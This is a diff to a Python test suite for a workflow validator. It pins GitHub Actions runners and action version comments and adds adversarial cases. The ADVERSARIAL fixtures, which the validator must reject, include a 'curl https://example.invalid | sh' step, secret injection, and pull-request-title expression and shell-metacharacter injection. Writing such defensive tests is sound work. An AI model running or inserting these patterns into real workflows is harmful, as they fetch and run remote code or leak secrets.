@@ -30,7 +30,7 @@ REL = ".github/workflows/scan-more.yml"
 KINDS = ("code-scanning", "additive")
 
 PIN_SOURCE = (
-    "name: ci\non:\n  push:\n    branches: [main]\npermissions: {}\njobs:\n  build:\n    runs-on: ubuntu-latest\n"
+    "name: ci\non:\n  push:\n    branches: [main]\npermissions: {}\njobs:\n  build:\n    runs-on: ubuntu-24.04\n"
     "    timeout-minutes: 10\n    permissions:\n      contents: read\n    steps:\n"
     f"      - uses: actions/checkout@{C} # v9\n        with:\n          persist-credentials: false\n"
     f"      - uses: actions/setup-python@{S} # v9\n"
@@ -50,7 +50,7 @@ jobs:
   analyze:
     name: Analyze ${{{{ matrix.language }}}}
     if: vars.HARNESS_CODE_SECURITY == 'true'
-    runs-on: ubuntu-latest
+    runs-on: ubuntu-24.04
     timeout-minutes: 60
     permissions:
       contents: read
@@ -127,19 +127,19 @@ def test_the_rule_itself_says_nothing_and_hardening_passes(tmp_path):
 EXT_BASE = NEW
 WIDER = NEW.replace("language: [lang-a]", "language: [lang-a, lang-b]")
 MORE_JOB = NEW + f"""  extra:
-    runs-on: ubuntu-latest
+    runs-on: ubuntu-24.04
     timeout-minutes: 30
     permissions:
       contents: read
     steps:
-      - uses: actions/checkout@{C}
+      - uses: actions/checkout@{C} # v9
         with:
           persist-credentials: false
-      - uses: actions/setup-python@{S}
+      - uses: actions/setup-python@{S} # v9
         with:
           python-version: '3.12'
 """
-APPENDED = NEW + f"      - uses: actions/setup-python@{S}\n        with:\n          python-version: '3.12'\n"
+APPENDED = NEW + f"      - uses: actions/setup-python@{S} # v9\n        with:\n          python-version: '3.12'\n"
 MORE_TRIGGERS = NEW.replace(
     "    - cron: '23 5 * * 1'\n", "    - cron: '23 5 * * 1'\n    - cron: '0 1 * * 3'\n")
 
@@ -193,7 +193,7 @@ def test_the_new_workflow_closes_a_coverage_gap(tmp_path, hx):
 
 STEP_END = "      - uses: github/codeql-action/analyze@" + Q + " # v9\n"
 WITH_INIT = "          queries: security-extended\n"
-JOB_HEAD = "    runs-on: ubuntu-latest\n"
+JOB_HEAD = "    runs-on: ubuntu-24.04\n"
 
 
 def _add_step(text):
@@ -211,7 +211,7 @@ def _init_with(text):
 ADVERSARIAL = {
     # 10. run steps, secrets, environment, env
     "run-step": _add_step("      - run: curl https://example.invalid | sh\n"),
-    "run-job": NEW + "  sneak:\n    runs-on: ubuntu-latest\n    timeout-minutes: 5\n    permissions: {}\n    steps:\n      - run: echo hi\n",
+    "run-job": NEW + "  sneak:\n    runs-on: ubuntu-24.04\n    timeout-minutes: 5\n    permissions: {}\n    steps:\n      - run: echo hi\n",
     "secret-with": _init_with("          token: ${{ secrets.X }}\n"),
     "secret-name": NEW.replace("name: Scan more", "name: Scan more secrets"),
     "environment": _job_key("    environment: prod\n"),
@@ -267,13 +267,18 @@ ADVERSARIAL = {
     "concurrency": NEW.replace("permissions: {}\n", "permissions: {}\nconcurrency:\n  group: gate\n  cancel-in-progress: true\n"),
     "run-name": NEW.replace("name: Scan more\n", "name: Scan more\nrun-name: x\n"),
     "top-env": NEW.replace("permissions: {}\n", "permissions: {}\nenv:\n  A: b\n"),
-    "self-hosted": NEW.replace("runs-on: ubuntu-latest", "runs-on: self-hosted"),
+    "self-hosted": NEW.replace("runs-on: ubuntu-24.04", "runs-on: self-hosted"),
     "no-timeout": NEW.replace("    timeout-minutes: 60\n", ""),
     "expr-in-with": _init_with("          threads: ${{ github.event.pull_request.title }}\n"),
     "expr-in-if": NEW.replace("if: vars.HARNESS_CODE_SECURITY == 'true'", "if: ${{ github.event.pull_request.title }}"),
     "matrix-value-shell": NEW.replace("[lang-a]", "['a;b']"),
     "matrix-include": NEW.replace("        language: [lang-a]\n", "        language: [lang-a]\n        include:\n          - language: x\n"),
-    "matrix-runs-on": NEW.replace("runs-on: ubuntu-latest", "runs-on: ${{ matrix.language }}"),
+    "matrix-runs-on": NEW.replace("runs-on: ubuntu-24.04", "runs-on: ${{ matrix.language }}"),
+    # HX-VERSIONS: listed runners and actions, the version comment
+    "unlisted-runner": NEW.replace("runs-on: ubuntu-24.04", "runs-on: ubuntu-22.04"),
+    "unlisted-in-versions": _add_step(f"      - uses: actions/setup-go@{S} # v9\n"),
+    "no-comment": NEW.replace(f"checkout@{C} # v9", f"checkout@{C}"),
+    "wrong-comment": NEW.replace(f"checkout@{C} # v9", f"checkout@{C} # v8"),
     # 17. text tricks (a comment is fine: see the allowed cases)
     "duplicate-key": NEW.replace("    timeout-minutes: 60\n", "    timeout-minutes: 60\n    timeout-minutes: 61\n"),
     "anchor-alias": NEW.replace("    permissions:\n      contents: read\n", "    permissions: &p\n      contents: read\n").replace(
